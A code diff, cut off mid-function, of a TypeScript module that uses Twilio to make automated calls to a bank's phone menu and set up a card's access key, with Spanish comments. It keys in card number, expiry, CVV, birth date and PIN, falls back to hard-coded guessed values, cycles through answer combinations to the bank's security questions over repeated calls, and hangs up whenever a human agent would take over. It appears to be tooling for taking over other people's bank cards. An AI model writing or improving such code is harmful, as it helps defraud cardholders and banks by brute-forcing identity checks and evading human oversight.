@@ -1,7 +1,9 @@
 import twilio from "twilio";
 import { isInvalidSpeech, listenThen } from "./twiml";
 
-/** Datos del comando /clave. Ver comentarios de origen en el bot. */
+const VoiceResponse = twilio.twiml.VoiceResponse;
+
+/** Datos que el IVR puede pedir durante el cuestionario de alta de clave. */
 export interface ClaveInputs {
   card: string;
   expiry: string;
@@ -13,9 +15,10 @@ export interface ClaveInputs {
   phone: string;
 }
 
-export const FIXED_CLAVE_NIP = "2402";
-export const FIXED_CLAVE_PHONE = "9994357898";
-export const FIXED_CLAVE_CP = "86250";
+/** Valores fijos que se usan cuando el dato no fue proporcionado. */
+export const FIXED_CLAVE_NIP = "280700";
+export const FIXED_CLAVE_PHONE = "5512345678";
+export const FIXED_CLAVE_CP = "06600";
 
 export interface ClaveState {
   phase: "greeting" | "prefix" | "questionnaire" | "confirm" | "verify" | "done";
@@ -23,20 +26,39 @@ export interface ClaveState {
   attempts: Record<string, number>;
   qcount: number;
   succeeded: boolean;
-  tokenDancing: boolean;
+  /** true mientras estamos en el "baile" del token (2,2,2 hasta que pida la fecha). */
+  tokenDancing?: boolean;
+  /** Veces que ya se marcó 2 en el baile actual. */
   tokenDancingCount?: number;
-  failReason?: "service_unavailable" | "card_blocked" | "clave_already_set" | "clave_block" | "card_invalid" | "invalid_prefix_response" | "question_attempts_exhausted" | "questionnaire_limit" | "verification_failed" | "ivr_hangup" | "combos_exhausted" | "twilio_call_failed";
+  /** Motivo del fallo cuando succeeded=false y se agotan reintentos o el IVR cuelga. */
+  failReason?:
+    | "service_unavailable"
+    | "card_blocked"
+    | "clave_already_set"
+    | "clave_block"
+    | "card_invalid"
+    | "invalid_prefix_response"
+    | "question_attempts_exhausted"
+    | "questionnaire_limit"
+    | "verification_failed"
+    | "ivr_hangup"
+    | "combos_exhausted"
+    | "twilio_call_failed";
+  /** Última frase escuchada, útil para depurar por qué colgó. */
   failPhrase?: string;
   lastSpeech?: string;
-  combo?: Partial<Record<string, string>>;
+  /** Combo actual de respuestas variables. */
+  combo?: ClaveCombination;
+  /** Índice del combo en CLAVE_COMBINATIONS. */
   comboIndex?: number;
+  /** true si el saldo ocurrió DURANTE el flujo de clave: no disparar captura de saldo. */
   pendingSaldo?: boolean;
-  /** Ronda de preguntas dentro de la llamada: 1 o 2. */
-  ronda?: number;
-  /** Última pregunta contestada, para repetirla si el IVR la rechaza. */
-  lastKey?: string;
-  /** Combo de la segunda ronda (comboIndex + 1). */
-  combo2?: Partial<Record<string, string>>;
+  /** Ronda actual del cuestionario: 1 = normal, 2 = segunda vuelta con combo distinto. */
+  ronda?: 1 | 2;
+  /** Última pregunta contestada (para detectar la última del combo y reintentar con otro). */
+  lastKey?: QuestionKey;
+  /** Combo alternativo que se usó en la ronda 2 (para contabilizarlo en el siguiente intento). */
+  combo2?: ClaveCombination;
 }
 
 export interface ClaveCombination {
@@ -48,23 +70,30 @@ export interface ClaveCombination {
 }
 
 /**
- * Combinaciones por llamada, dos por llamada (ronda 1 y ronda 2).
- * Orden: cada positiva sola, luego las parejas, luego la terna.
- *   0 base · 1 otra tarjeta · 2 compra · 3 retiros · 4 otra tarjeta+compra
- *   5 otra tarjeta+retiros · 6 compra+retiros · 7 todas
+ * Cuatro llamadas de dos rondas cada una: en cada llamada se prueba el combo base y,
+ * si el IVR rechaza al final (después de hipotecario/banca), la ronda 2 usa el combo
+ * alternativo. Orden: base, otra tarjeta, compra, retiros, pares de positivos, todos.
+ * Así cada combinación de uno o dos positivos se prueba en la misma llamada que su base.
  */
-export const CLAVE_COMBINATIONS: readonly ClaveCombination[] = [
-  { compra: "2", retiros: "0", cuantasTarjetas: "0", otrasTarjetas: "2", hipotecario: "2" },
-  { compra: "2", retiros: "0", cuantasTarjetas: "1", otrasTarjetas: "1", hipotecario: "2" },
-  { compra: "1", retiros: "0", cuantasTarjetas: "0", otrasTarjetas: "2", hipotecario: "2" },
-  { compra: "2", retiros: "1", cuantasTarjetas: "0", otrasTarjetas: "2", hipotecario: "2" },
-  { compra: "1", retiros: "0", cuantasTarjetas: "1", otrasTarjetas: "1", hipotecario: "2" },
-  { compra: "2", retiros: "1", cuantasTarjetas: "1", otrasTarjetas: "1", hipotecario: "2" },
-  { compra: "1", retiros: "1", cuantasTarjetas: "0", otrasTarjetas: "2", hipotecario: "2" },
-  { compra: "1", retiros: "1", cuantasTarjetas: "1", otrasTarjetas: "1", hipotecario: "2" },
+export const CLAVE_COMBINATIONS: ClaveCombination[] = [
+  // Base: nada positivo
+  { cuantasTarjetas: "0", compra: "2", retiros: "2", hipotecario: "2", otrasTarjetas: "2" },
+  // Solo otra tarjeta
+  { cuantasTarjetas: "1", compra: "2", retiros: "2", hipotecario: "2", otrasTarjetas: "1" },
+  // Solo compra
+  { cuantasTarjetas: "0", compra: "1", retiros: "2", hipotecario: "2", otrasTarjetas: "2" },
+  // Solo retiros
+  { cuantasTarjetas: "0", compra: "2", retiros: "1", hipotecario: "2", otrasTarjetas: "2" },
+  // Otra tarjeta + compra
+  { cuantasTarjetas: "1", compra: "1", retiros: "2", hipotecario: "2", otrasTarjetas: "1" },
+  // Otra tarjeta + retiros
+  { cuantasTarjetas: "1", compra: "2", retiros: "1", hipotecario: "2", otrasTarjetas: "1" },
+  // Compra + retiros
+  { cuantasTarjetas: "0", compra: "1", retiros: "1", hipotecario: "2", otrasTarjetas: "2" },
+  // Todos positivos
+  { cuantasTarjetas: "1", compra: "1", retiros: "1", hipotecario: "2", otrasTarjetas: "1" },
 ];
 
-/** Máximo de llamadas de clave: cuatro llamadas de dos rondas. */
 export const MAX_CLAVE_CALL_ATTEMPTS = 9;
 
 export function initialClaveState(): ClaveState {
@@ -75,36 +104,44 @@ export function initialClaveState(): ClaveState {
     qcount: 0,
     succeeded: false,
     tokenDancing: false,
+    tokenDancingCount: 0,
     ronda: 1,
   };
 }
 
-export const MAX_QUESTION_CALLBACKS = 40;
-const QUESTIONNAIRE_SPEECH_TIMEOUT: "auto" = "auto";
+const MAX_QUESTION_CALLBACKS = 40;
+const QUESTIONNAIRE_SPEECH_TIMEOUT = "auto" as const;
 const MAX_TOKEN_DANCE = 2;
-/** Repeticiones máximas de una misma pregunta antes de abandonar. */
 const MAX_ANSWER_TRIES = 3;
 
 export type QuestionKey =
-  | "token" | "card" | "vencimiento" | "cvv" | "fechaNac" | "edad" | "cp"
-  | "nip" | "telefono" | "retiros" | "tarjetasCredito" | "cuantasTarjetas"
-  | "otrasTarjetas" | "compra" | "otraCompra" | "hipotecario" | "automotriz"
+  | "token"
+  | "card"
+  | "vencimiento"
+  | "cvv"
+  | "fechaNac"
+  | "edad"
+  | "cp"
+  | "nip"
+  | "telefono"
+  | "retiros"
+  | "tarjetasCredito"
+  | "cuantasTarjetas"
+  | "otrasTarjetas"
+  | "compra"
+  | "otraCompra"
+  | "hipotecario"
+  | "automotriz"
   | "banca";
 
-const PERSONAL_KEYS: ReadonlySet<QuestionKey> = new Set([
-  "fechaNac", "edad", "cp", "nip", "telefono",
-]);
+const PERSONAL_KEYS = new Set<QuestionKey>(["fechaNac", "edad", "cp", "nip", "telefono"]);
+/** Preguntas que cierran el combo: al fallar aquí tiene sentido reintentar con otro combo. */
+const ULTIMAS = new Set<QuestionKey>(["hipotecario", "banca"]);
 
-/** Preguntas que cierran la ronda. */
-const ULTIMAS: ReadonlySet<string> = new Set(["hipotecario", "banca"]);
-
-const OPTION_ANSWERS: Record<
-  "retiros" | "tarjetasCredito" | "cuantasTarjetas" | "otrasTarjetas"
-  | "compra" | "otraCompra" | "hipotecario" | "automotriz",
-  readonly [string, string]
-> = {
+/** Pares (A,B) para alternar entre intentos de la misma pregunta. */
+const OPTION_ANSWERS: Record<string, [string, string]> = {
   retiros: ["0", "0"],
-  tarjetasCredito: ["2", "2"],
+  tarjetasCredito: ["0", "0"],
   cuantasTarjetas: ["0", "0"],
   otrasTarjetas: ["2", "2"],
   compra: ["2", "2"],
@@ -114,136 +151,91 @@ const OPTION_ANSWERS: Record<
 };
 
 export function classifyQuestion(speech: string): QuestionKey | null {
-  const s = (speech ?? "").toLowerCase();
-  if (!s.trim()) return null;
-  if (/token/.test(s)) return "token";
-  if (/hipotecari/.test(s)) return "hipotecario";
-  if (/automotriz|autom[oó]vil|cr[eé]dito\s+auto/.test(s)) return "automotriz";
-  if (/otra\s+compra|otro\s+consumo/.test(s)) return "otraCompra";
-  if (
-    /cu[aá]nt\w*\s+tarjeta|cantidad\s+de\s+tarjeta|n[uú]mero\s+de\s+tarjetas\s+de\s+cr[eé]dito|digite.*n[uú]mero.*tarjeta/.test(s)
-  ) return "cuantasTarjetas";
-  if (/otra[s]?\s+tarjeta|tarjeta[s]?\s+adicional|adicional.*tarjeta|manejas\s+tarjeta/.test(s)) return "otrasTarjetas";
-  if (/nacimiento/.test(s)) return "fechaNac";
-  if (/vencimiento|\bmes\b.*\ba[ñn]o\b|\ba[ñn]o\b.*\bmes\b|\ba[ñn]o\b/.test(s)) return "vencimiento";
-  if (/parte\s+posterior|tres\s+[uú]ltimos|c[oó]digo\s+de\s+seguridad|informaci[oó]n\s+de\s+tu\s+tarjeta/.test(s)) return "cvv";
-  if (/postal/.test(s)) return "cp";
-  if (/tel[eé]f[oó]n/.test(s)) return "telefono";
-  if (/\bedad\b/.test(s)) return "edad";
-  if (/retiro/.test(s)) return "retiros";
-  if (/\bnip\b|\bnid\b|\bnick\b|\bmip\b/.test(s)) return "nip";
-  if (/n[uú]mero\s+de\s+cuenta|captura.*(n[uú]mero|pl[aá]stico|tarjeta|pl[aá]stico|tarjeta)/.test(s)) return "card";
-  if (/banca|banco\s+en\s+l[ií]nea/.test(s)) return "banca";
-  if (/tarjeta[s]?\s+de\s+cr[eé]dito/.test(s)) return "tarjetasCredito";
-  if (/compra|consumo/.test(s)) return "compra";
+  const text = speech.toLowerCase();
+  if (/token/.test(text)) return "token";
+  if (/hipotecari/.test(text)) return "hipotecario";
+  if (/automotriz|autom[oó]vil|cr[eé]dito\s+de\s+auto/.test(text)) return "automotriz";
+  if (/otra\s+compra|otro\s+consumo/.test(text)) return "otraCompra";
+  if (/cu[aá]ntas\s+tarjetas|n[uú]mero\s+de\s+tarjetas/.test(text)) return "cuantasTarjetas";
+  if (/tarjetas\s+adicionales|otras\s+tarjetas/.test(text)) return "otrasTarjetas";
+  if (/nacimiento/.test(text)) return "fechaNac";
+  if (/vencimiento|mes\s+y\s+a[nñ]o|a[nñ]o/.test(text)) return "vencimiento";
+  if (/parte\s+posterior|[uú]ltimos\s+tres\s+d[ií]gitos|c[oó]digo\s+de\s+seguridad/.test(text)) return "cvv";
+  if (/c[oó]digo\s+postal/.test(text)) return "cp";
+  if (/tel[eé]fono/.test(text)) return "telefono";
+  if (/\bedad\b/.test(text)) return "edad";
+  if (/retiro/.test(text)) return "retiros";
+  if (/\bnip\b|\bnid\b|\bnick\b|\bmip\b/.test(text)) return "nip";
+  if (/n[uú]mero\s+de\s+cuenta|captura\s+(?:el\s+)?(?:n[uú]mero\s+de\s+)?(?:tu\s+)?tarjeta/.test(text)) return "card";
+  if (/banca|banco\s+en\s+l[ií]nea/.test(text)) return "banca";
+  if (/tarjetas\s+de\s+cr[eé]dito/.test(text)) return "tarjetasCredito";
+  if (/compra|consumo/.test(text)) return "compra";
   return null;
 }
 
+/** Frases con las que el IVR confirma la creación de la clave. */
 export function isClaveCreatedPhrase(speech: string): boolean {
-  const s = (speech ?? "").toLowerCase();
-  return (
-    /clave.*creada/.test(s) ||
-    /clave\s+(fue|ha\s+sido|ha\s+quedado)\s+asignada/.test(s) ||
-    /clave.*generada/.test(s) ||
-    /creada\s+exitosamente/.test(s) ||
-    /asignada\s+exitosamente/.test(s) ||
-    /ha\s+sido\s+creada/.test(s) ||
-    /fue\s+creada/.test(s) ||
-    /se\s+ha\s+generado/.test(s) ||
-    /nueva\s+clave\s+(fue|ha\s+sido)\s+asignada/.test(s)
-  );
+  const text = speech.toLowerCase();
+  return /clave\s+(?:ha\s+sido\s+)?creada|clave\s+generada|clave\s+fue\s+creada|clave\s+asignada\s+exitosamente|creada\s+exitosamente|se\s+ha\s+creado\s+tu\s+clave|ya\s+tiene\s+nip\s+de\s+consulta/.test(text);
 }
 
-export function isSameClavePhrase(speech: string): boolean {
-  const s = (speech ?? "").toLowerCase();
-  return (
-    /no puede ser igual a la que ten[ií]as asignada/.test(s) ||
-    /clave.*igual.*asignada anteriorment/.test(s)
-  );
+/** El IVR rechaza la nueva clave por ser igual a una anterior. */
+function isSameClavePhrase(speech: string): boolean {
+  return /igual\s+a\s+(?:la\s+)?clave\s+anterior|igual\s+a\s+una\s+clave\s+anterior|no\s+puede\s+ser\s+igual\s+a\s+(?:la|una)\s+clave/i.test(speech);
 }
 
+/** El IVR pide capturar la nueva clave de 6 dígitos (o explica sus requisitos). */
 export function isSuccessPhrase(speech: string): boolean {
-  const s = (speech ?? "").toLowerCase();
-  return (
-    /6\s*d[ií]gitos/.test(s) ||
-    /seis\s*d[ií]gitos/.test(s) ||
-    /no debe ser igual a la anterior/.test(s) ||
-    /nueva clave/.test(s) ||
-    /consecutiv/.test(s) ||
-    /marca\s+tu\s+(n[uú]mero\s+de\s+)?clave/.test(s)
-  );
+  return /captura\s+tu\s+nueva\s+clave|seis\s+d[ií]gitos|6\s+d[ií]gitos|que\s+no\s+sea\s+igual\s+a\s+(?:la|tu)\s+clave|nueva\s+clave|no\s+debe\s+ser\s+igual\s+a\s+(?:la|tu)\s+clave|no\s+deben\s+ser\s+n[uú]meros\s+consecutivos|captura\s+clave|marca\s+clave|ingresa\s+clave|proporciona\s+clave/i.test(speech);
 }
 
+/** Mensajes de sistema caído o servicio no disponible. */
 export function isServiceUnavailablePhrase(speech: string): boolean {
-  const s = (speech ?? "").toLowerCase();
-  if (!s.trim()) return false;
-  return (
-    /servicio no se encuentra disponible/.test(s) ||
-    /servicio no est[aá] disponible/.test(s) ||
-    /por el momento.*no.*disponible/.test(s) ||
-    /en este momento.*no.*disponible/.test(s) ||
-    /sistema no est[aá] disponible/.test(s) ||
-    /no podemos atender/.test(s) ||
-    /temporalmente fuera de servicio/.test(s)
-  );
+  return /no\s+(?:me|es)\s+(?:es\s+)?posible\s+(?:realizar|procesar|atender)|servicio\s+no\s+disponible|sistema\s+no\s+disponible|fuera\s+de\s+servicio|intenta\s+m[aá]s\s+tarde|intenta\s+nuevamente\s+m[aá]s\s+tarde|no\s+es\s+posible\s+atender/i.test(speech);
 }
 
-/** ¿El IVR avisó que la información proporcionada no es correcta? */
-export function isWrongInfoPhrase(speech: string): boolean {
-  const s = (speech ?? "").toLowerCase();
-  return (
-    /informaci[oó]n\s+que\s+(se\s+)?proporcion/.test(s) &&
-    /no\s+es\s+correcta/.test(s)
-  );
+/** La información dada no es correcta: puede reintentarse con otra respuesta. */
+function isWrongInfoPhrase(speech: string): boolean {
+  return /informaci[oó]n\s+(?:que\s+)?(?:me|nos)\s+(?:proporcionaste|proporcionaste)/i.test(speech) &&
+    /no\s+es\s+correcta|no\s+son\s+correctas|es\s+incorrecta/i.test(speech);
 }
 
+/** Frases que anuncian transferencia a una persona: colgar de inmediato. */
 export function isTransferPhrase(speech: string): boolean {
-  const s = (speech ?? "").toLowerCase();
-  if (!s.trim()) return false;
-  if (/su\s+llamada\s+ser[aá]/.test(s)) return true;
-  if (/transferi/.test(s)) return true;
-  if (/ejecutivos?\s+(continu[aá]n\s+)?ocupados/.test(s)) return true;
-  if (/no\s+cuelgue\s+su\s+llamada.{0,80}ejecutivos?/.test(s)) return true;
-  if (/ser[aá]s\s+atendid\w*.{0,30}ejecutiv/.test(s)) return true;
-  if (/no\s+podemos\s+continuar\s+sin\s+una\s+respuesta/.test(s)) return true;
-  if (/asesor|ejecutivo|operador|representante|agente/.test(s)) return true;
-  return false;
+  return /comunico\s+a\s+(?:la\s+)?l[ií]nea\s+directa|l[ií]nea\s+directa\s+de\s+atenci[oó]n|transferir|transferencia|te\s+comunico\s+con|ser[aá]s\s+transferido|te\s+transfiero|con\s+un\s+(?:ejecutivo|asesor|operador|representante|agente)|con\s+un\s+asesor\s+en\s+l[ií]nea|un\s+ejecutivo\s+(?:te|lo)\s+atender[aá]|en\s+un\s+momento\s+te\s+atendemos|en\s+un\s+momento\s+un\s+ejecutivo|no\s+podemos\s+continuar\s+sin\s+una\s+respuesta/i.test(speech);
 }
 
 function personalValue(key: QuestionKey, inputs: ClaveInputs): string {
-  switch (key) {
-    case "fechaNac":
-      return inputs.birthDate;
-    case "edad": {
-      if (inputs.birthDate?.length === 8) {
-        const dd = Number(inputs.birthDate.slice(0, 2));
-        const mm = Number(inputs.birthDate.slice(2, 4));
-        const yyyy = Number(inputs.birthDate.slice(4, 8));
-        const now = new Date();
-        let age = now.getFullYear() - yyyy;
-        if (now.getMonth() + 1 < mm || (now.getMonth() + 1 === mm && now.getDate() < dd)) age--;
-        return String(Math.max(0, age)).padStart(2, "0");
+  if (key === "fechaNac") return inputs.birthDate;
+  if (key === "edad") {
+    if (inputs.birthDate.length === 8) {
+      const day = Number(inputs.birthDate.slice(0, 2));
+      const month = Number(inputs.birthDate.slice(2, 4));
+      const year = Number(inputs.birthDate.slice(4));
+      const now = new Date();
+      let age = now.getFullYear() - year;
+      if (
+        now.getMonth() + 1 < month ||
+        (now.getMonth() + 1 === month && now.getDate() < day)
+      ) {
+        age -= 1;
       }
-      return inputs.age || "";
+      return String(Math.max(0, age)).padStart(2, "0");
     }
-    case "cp":
-      return inputs.postalCode || FIXED_CLAVE_CP;
-    case "nip":
-      return inputs.nip || FIXED_CLAVE_NIP;
-    case "telefono":
-      return inputs.phone || FIXED_CLAVE_PHONE;
-    default:
-      return "";
+    return inputs.age;
   }
+  if (key === "cp") return inputs.postalCode || FIXED_CLAVE_CP;
+  if (key === "nip") return inputs.nip || FIXED_CLAVE_NIP;
+  return inputs.phone || FIXED_CLAVE_PHONE;
 }
 
 function bancaValue(includeToken: boolean, _attempt: number): string {
   return includeToken ? "1" : "2";
 }
 
-/** Combo vigente según la ronda: la 1 usa el de la llamada, la 2 el siguiente. */
-function comboActual(state: ClaveState): Partial<Record<string, string>> | undefined {
-  return (state.ronda ?? 1) >= 2 ? (state.combo2 ?? state.combo) : state.combo;
+function comboActual(state: ClaveState): ClaveCombination | undefined {
+  if ((state.ronda ?? 1) >= 2 && state.combo2) return state.combo2;
+  return state.combo;
 }
 
 export interface ClavePrefix {
@@ -251,8 +243,11 @@ export interface ClavePrefix {
   ignoreInvalid: Set<number>;
 }
 
-export function buildClavePrefix(_inputs?: ClaveInputs): ClavePrefix {
-  return { responses: ["5", "2"], ignoreInvalid: new Set<number>() };
+export function buildClavePrefix(inputs: ClaveInputs): ClavePrefix {
+  return {
+    responses: ["5", "2"],
+    ignoreInvalid: new Set(),
+  };
 }
 
 export interface BuildClaveParams {
@@ -272,49 +267,51 @@ export interface BuildClaveResult {
   finished: boolean;
 }
 
+/** Esperas cortas: más largas al reintentar por si el IVR tarda en armar el colector. */
 function playDigits(
-  response: InstanceType<typeof twilio.twiml.VoiceResponse>,
+  response: InstanceType<typeof VoiceResponse>,
   digits: string,
-  key: QuestionKey | "personal" = "personal",
+  key = "",
   attempt = 0,
 ): void {
-  const lead =
-    key === "token"
-      ? "ww"
-      : key === "vencimiento" || key === "cvv"
-        ? (attempt >= 1 ? "www" : "ww")
-        : "w";
+  const lead = key === "token"
+    ? "ww"
+    : key === "vencimiento" || key === "cvv"
+      ? (attempt >= 1 ? "www" : "ww")
+      : "w";
   response.play({ digits: `${lead}${digits}` });
 }
 
-const OPTION_CUE =
-  /marca\s*[12]\b|marca\s+(uno|dos)\b|para\s+no\b|para\s+(as[ií]|s[ií])\b/;
-
+/** El IVR ya terminó de listar las opciones de una pregunta de sí/no. */
+const OPTION_CUE = /marca\s*[12]\b|marca\s+(?:uno|dos)\b|para\s+no\b|para\s+(?:as[ií]|s[ií])\b/i;
 const YESNO_KEYS = new Set<QuestionKey>([
-  "tarjetasCredito", "otrasTarjetas", "compra", "otraCompra",
-  "hipotecario", "automotriz", "banca",
+  "compra", "otraCompra", "hipotecario", "automotriz", "otrasTarjetas", "retiros", "banca",
 ]);
 
+/**
+ * Otras tarjetas: siempre 4w (cola larga de opciones).
+ * Resto de sí/no: si aún no suenan las opciones, 7w; si ya sonaron o es reintento, 2w.
+ */
 function playOptionDigits(
-  response: InstanceType<typeof twilio.twiml.VoiceResponse>,
+  response: InstanceType<typeof VoiceResponse>,
   digits: string,
   key: QuestionKey,
+  attempt: number,
   speechResult: string,
 ): void {
   if (key === "otrasTarjetas") {
-    response.play({ digits: `wwww${digits}` });
+    response.play({ digits: `${"w".repeat(4)}${digits}` });
     return;
   }
-  const heardOptions = OPTION_CUE.test((speechResult ?? "").toLowerCase());
-  const isRetry = /no fue recibida|escuchar nuevamente|no es correcta|intenta de nuevo|inv[aá]lid/i.test(speechResult ?? "");
+  const isRetry = /otra\s+vez|de\s+nuevo|nuevamente|repite|repetir/i.test(speechResult);
+  const heardOptions = OPTION_CUE.test(speechResult);
   const waitTail = YESNO_KEYS.has(key) && !heardOptions && !isRetry;
-  const lead = waitTail ? "wwwwwww" : "ww";
+  const lead = "w".repeat(waitTail ? 7 : 2);
   response.play({ digits: `${lead}${digits}` });
 }
 
 export function buildClaveTwiml(params: BuildClaveParams): BuildClaveResult {
   const { inputs, includeToken, newClave, speechResult, actionBaseUrl, seed } = params;
-  const VoiceResponse = twilio.twiml.VoiceResponse;
   const response = new VoiceResponse();
   const state: ClaveState = params.state
     ? { ...params.state, attempts: { ...params.state.attempts } }
@@ -325,104 +322,135 @@ export function buildClaveTwiml(params: BuildClaveParams): BuildClaveResult {
     state.phase = "done";
     state.succeeded = succeeded;
     if (!succeeded && !state.failReason) state.failReason = "ivr_hangup";
-    if (!succeeded && speechResult) state.lastSpeech = speechResult.slice(0, 200);
+    if (!succeeded) state.lastSpeech = speechResult.slice(0, 200);
     return { xml: response.toString(), state, justSucceeded, finished: true };
   };
 
-  const keepListening = (speechTimeout?: number | "auto"): BuildClaveResult => {
-    const timeout =
-      speechTimeout ??
-      (state.phase === "questionnaire" ? QUESTIONNAIRE_SPEECH_TIMEOUT : "auto");
-    listenThen(response, actionBaseUrl, timeout);
+  const keepListening = (timeout?: number | "auto"): BuildClaveResult => {
+    const listenTimeout =
+      timeout !== undefined ? timeout : QUESTIONNAIRE_SPEECH_TIMEOUT;
+    listenThen(response, actionBaseUrl, listenTimeout);
     return { xml: response.toString(), state, justSucceeded: false, finished: false };
   };
 
   if (state.phase === "greeting") {
-    state.phase = "prefix";
-    state.prefixStep = 0;
+    // 1 segundo de espera y después marca 5.
+    response.play({
+      digits: `${"w".repeat(2)}5`,
+    });
+
+    // 1 segundo de espera y después marca 2.
+    response.play({
+      digits: `${"w".repeat(2)}2`,
+    });
+
+    // 4.5 segundos de espera y después marca la tarjeta.
+    response.play({
+      digits: `${"w".repeat(9)}${inputs.card}`,
+    });
+
+    // La tarjeta ya se envió una vez: continuar con el cuestionario normal.
+    state.phase = "questionnaire";
+    state.prefixStep = 2;
+    state.attempts.card = 1;
+    state.lastKey = "card";
+
+    // Después de la tarjeta, vuelve a escuchar al IVR.
     return keepListening();
   }
 
-  // Baile del token.
+  // ── Baile del token: solo se sale cuando cambia la pregunta ──
+  // Se insiste con 2 hasta MAX_TOKEN_DANCE; se sale al escuchar cualquier pregunta
+  // distinta de "token" (vencimiento, CVV, fecha de nacimiento, etc.).
   if (state.tokenDancing) {
     const danceKey = classifyQuestion(speechResult);
     if (danceKey === "vencimiento") {
       state.tokenDancing = false;
       state.tokenDancingCount = 0;
+      const n = (state.attempts.vencimiento ?? 0) + 1;
+      state.attempts.vencimiento = n;
       response.play({ digits: `ww${inputs.expiry}` });
-      state.attempts["vencimiento"] = (state.attempts["vencimiento"] ?? 0) + 1;
       state.lastKey = "vencimiento";
       return keepListening();
     }
     if (danceKey !== null && danceKey !== "token") {
+      // El IVR ya cambió de pregunta: caer al flujo normal para contestarla.
       state.tokenDancing = false;
       state.tokenDancingCount = 0;
     } else {
-      if (/no podemos continuar sin una respuesta/i.test(speechResult)) {
+      if (/no\s+podemos\s+continuar\s+sin\s+una\s+respuesta/i.test(speechResult)) {
+        // La pregunta ya no es el token: salir del baile y dejar que el IVR continúe.
         state.tokenDancing = false;
         state.tokenDancingCount = 0;
-        state.attempts["token"] = 2;
+        state.attempts.token = 2;
         return keepListening();
       }
-      const danceCount = state.tokenDancingCount ?? 0;
-      if (danceCount < MAX_TOKEN_DANCE) {
+      const count = state.tokenDancingCount ?? 0;
+      if (count < MAX_TOKEN_DANCE) {
+        // Sigue en el menú del token (o silencio): insistir con 2.
         response.play({ digits: "ww2" });
-        state.tokenDancingCount = danceCount + 1;
+        state.tokenDancingCount = count + 1;
         state.qcount += 1;
         return keepListening();
       }
+      // Agotado el baile: salir y procesar lo que venga.
       state.tokenDancing = false;
       state.tokenDancingCount = 0;
     }
   }
 
+  // El menú raíz enumera opciones con "operador" en el texto; no es transferencia real.
   const isMainMenu = state.phase === "prefix" && state.prefixStep === 0;
-  const tx = (speechResult ?? "").toLowerCase();
+  const tx = speechResult.toLowerCase();
+
+  // Recordatorio informativo sobre la clave/token (ASR: "tu clave de gel", "token cc").
+  // El IVR la explica antes de pedir la fecha de vencimiento; si se insiste con 2 aquí,
+  // se activa el menú de bloqueo de clave. Se deja de perseguir el token y se escucha.
   if (
     (state.attempts.token ?? 0) >= 1 &&
-    /le\s+recordamos\s+que\s+su\s+clave|es\s+la\s+llave\s+que\s+le\s+permite|servicios\s+automatizados\s+del\s+centro\s+de\s+contacto/.test(tx) &&
-    !/su\s+llamada\s+ser[aá]|ser[aá]s\s+atendid|ejecutiv|asesor|operador|transferi/.test(tx)
+    /para\s+(?:mejorar|fortalecer)\s+tu\s+seguridad|recuerda\s+que\s+la\s+clave|n[uú]mero\s+de\s+cualquier\s+otra\s+tarjeta|token\s+cc|clave\s+de\s+gel/.test(tx) &&
+    !/ejecutivo|asesor|operador|representante|agente|transferencia|te\s+comunico/.test(tx)
   ) {
     state.tokenDancing = false;
-    state.tokenDancingCount = 0;
     state.attempts.token = 2;
     return keepListening();
   }
 
+  // Transferencia temprana: si no hay pregunta reconocible y anuncia ejecutivo/asesor,
+  // el IVR ya decidió (cuenta bloqueada, sin datos, etc.). Colgar sin esperar más.
   const earlyKey = classifyQuestion(speechResult);
   if (!isMainMenu && earlyKey === null && isTransferPhrase(speechResult)) {
     if (isServiceUnavailablePhrase(speechResult)) {
       state.failReason = "service_unavailable";
-      state.failPhrase = speechResult.slice(0, 200).trim();
     } else {
-      const personalAttempted = [...PERSONAL_KEYS].some(
-        (k) => (state.attempts[k] ?? 0) > 0,
-      );
+      const personalAttempted = [...PERSONAL_KEYS].some((k) => (state.attempts[k] ?? 0) > 0);
       state.failReason = state.lastKey
         ? "combos_exhausted"
         : personalAttempted
           ? "clave_block"
           : "card_blocked";
-      state.failPhrase = speechResult.slice(0, 200).trim();
     }
+    state.failPhrase = speechResult.slice(0, 200);
     return finish(false);
   }
 
   if (state.phase === "prefix") {
     const { responses, ignoreInvalid } = buildClavePrefix(inputs);
     const step = state.prefixStep;
+
     if (!ignoreInvalid.has(step) && isInvalidSpeech(speechResult)) {
       state.failReason = "invalid_prefix_response";
       return finish(false);
     }
-    if (step < 0 || step >= responses.length) {
+
+    if (step >= responses.length) {
       state.phase = "questionnaire";
       return buildClaveTwiml({ ...params, state });
     }
-    playDigits(response, responses[step]!);
-    const next = step + 1;
-    state.prefixStep = next;
-    if (next >= responses.length) state.phase = "questionnaire";
+
+    playDigits(response, responses[step]!, String(step), 0);
+    state.prefixStep = step + 1;
+    if (state.prefixStep >= responses.length) state.phase = "questionnaire";
     return keepListening();
   }
 
@@ -433,15 +461,19 @@ export function buildClaveTwiml(params: BuildClaveParams): BuildClaveResult {
   }
 
   if (state.phase === "verify") {
-    if (isClaveCreatedPhrase(speechResult)) return finish(true, true);
+    if (isClaveCreatedPhrase(speechResult)) {
+      return finish(true, true);
+    }
     if (isSameClavePhrase(speechResult)) state.failReason = "clave_already_set";
     if (!state.failReason) state.failReason = "verification_failed";
     return finish(false);
   }
 
-  if (state.phase === "done") return finish(state.succeeded);
+  if (state.phase === "done") {
+    return finish(state.succeeded);
+  }
 
-  /* ── cuestionario ── */
+  // questionnaire
   state.qcount += 1;
   if (state.qcount > MAX_QUESTION_CALLBACKS) {
     state.failReason = "questionnaire_limit";
@@ -450,52 +482,52 @@ export function buildClaveTwiml(params: BuildClaveParams): BuildClaveResult {
 
   if (isServiceUnavailablePhrase(speechResult)) {
     state.failReason = "service_unavailable";
-    state.failPhrase = speechResult.slice(0, 200).trim();
     return finish(false);
   }
 
   if (
-    /deseas\s+que\s+te\s+comunique|para\s+comunicarte\s+con\s+un\s+(ejecutivo|asesor)|(llam[ae]|comuni[cq]\w+)\s+.{0,25}l[ií]nea\s+directa/i.test(speechResult)
+    /comunico\s+a\s+(?:la\s+)?l[ií]nea\s+directa|l[ií]nea\s+directa\s+de\s+atenci[oó]n/i.test(
+      speechResult,
+    )
   ) {
     state.failReason = "card_blocked";
     return finish(false);
   }
 
-  // La información no es correcta: si es una de las últimas preguntas, se
-  // cambia de ronda (el IVR reinicia solo) o se cuelga para que la siguiente
-  // llamada suba dos combos. Fuera de las últimas, se repite la misma pregunta.
+  // La información no es correcta. Si ya habíamos contestado la última pregunta del combo
+  // (hipotecario o banca), el IVR reinicia el cuestionario: preparar la ronda 2 con el
+  // siguiente combo. Si aún no contestamos la última, se repite la misma pregunta.
   if (isWrongInfoPhrase(speechResult)) {
-    const last = state.lastKey;
-    if (last && ULTIMAS.has(last)) {
-      const base = state.comboIndex ?? 0;
